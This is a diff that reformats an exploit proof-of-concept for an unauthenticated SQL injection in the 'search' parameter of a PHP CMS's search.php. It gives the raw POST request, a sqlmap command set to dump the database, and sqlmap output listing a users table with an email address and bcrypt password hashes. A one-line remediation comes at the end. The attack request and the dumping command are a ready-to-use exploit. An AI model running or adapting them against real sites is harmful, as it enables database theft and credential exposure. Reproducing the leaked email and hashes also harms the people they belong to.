@@ -1,12 +1,12 @@
-Title: SQL Injection (Unauthenticated)
 
-Proof of Concept [PoC]
+# Title: SQL Injection (Unauthenticated)
+
+# Proof of Concept [PoC]
 #--------------------------------------------------------------------
-Author: OHDUDEOKNICE
-Date: 12/18/2021
-Description: The web CMS (Content Management System) version 1.0.0 (as of 12/18/2021) is vulnerable to an Unauthenticated SQL Injection. For the search.php $_POST parameter 'search' is improperly sanitized.
-Source: https://github.com/sainab/cms
-
+# Author: OHDUDEOKNICE
+# Date: 12/18/2021
+# Description: The web CMS (Content Management System) version 1.0.0 (as of 12/18/2021) is vulnerable to an Unauthenticated SQL Injection. # For the search.php $_POST parameter 'search' is improperly sanitized.
+# Source: https://github.com/sainab/cms
 
 POST /cms/search.php HTTP/1.1
 Host: 127.0.0.1
@@ -31,10 +31,10 @@ Cookie: PHPSESSID=fnbb0s5qvureq413005lqrc1pg
 Connection: close
 
 search=A&submit=
-#--------------------------------------------------------------------
+# --------------------------------------------------------------------
 sqlmap -r req --threads=2 --time-sec=10 --level=4 --risk=3 --dump
 
-#SQLMap Output:------------------------------------------------------
+# SQLMap Output:------------------------------------------------------
 [23:19:25] [INFO] table 'cms.comments' dumped to CSV file '/root/.local/share/sqlmap/output/127.0.0.1/dump/cms/comments.csv'
 [23:19:25] [INFO] fetching columns for table 'users' in database 'cms'
 [23:19:25] [INFO] fetching entries for table 'users' in database 'cms'
@@ -47,7 +47,6 @@ Table: users
 | 46      | $2y$10$iusesomecrazystrings22 | siamweb  | subscriber | siamweb.co@gmail.com | <blank>    | <blank>       | $2y$12$2UQBAFQu5CwmRc5U5FgdV.z9Xh677Wl/czotk5JZTtE3x75.E0dwa | <blank>        |
 +---------+-------------------------------+----------+------------+----------------------+------------+---------------+--------------------------------------------------------------+----------------+
 
-
-#--------------------------------------------------------------------
+# --------------------------------------------------------------------
 Remediation:
 For the search.php $_POST parameter 'search' should be sanitized (for SQL Statements and parameterized sanitization)
